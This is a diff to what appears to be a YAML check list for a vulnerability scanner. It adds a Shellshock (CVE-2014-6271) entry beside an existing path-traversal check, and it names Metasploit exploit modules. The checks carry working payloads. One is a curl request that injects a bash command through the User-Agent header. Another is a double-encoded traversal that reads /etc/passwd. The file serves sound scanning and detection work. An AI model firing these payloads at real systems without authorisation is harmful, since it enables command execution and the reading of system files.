@@ -86,6 +86,14 @@
     cmd: curl -s --path-as-is {url}/cgi-bin/.%%32%65/.%%32%65/.%%32%65/.%%32%65/.%%32%65/etc/passwd
     confirm: 'root:.*:0:0:'
 
+- id: CVE-2014-6271
+  title: Shellshock — exécution de commandes via un en-tête HTTP (Bash)
+  exploit: msf exploit/multi/http/apache_mod_cgi_bash
+  check:
+    needs: curl
+    cmd: 'curl -s -A "() { :;}; echo; echo chocoscan_shellshock_ok" {url}'
+    confirm: chocoscan_shellshock_ok
+
 - id: CVE-2017-7269
   title: IIS 6.0 WebDAV — dépassement de tampon (ScStoragePathFromUrl)
   exploit: EDB-41738 · msf exploit/windows/iis/iis_webdav_scstoragepathfromurl
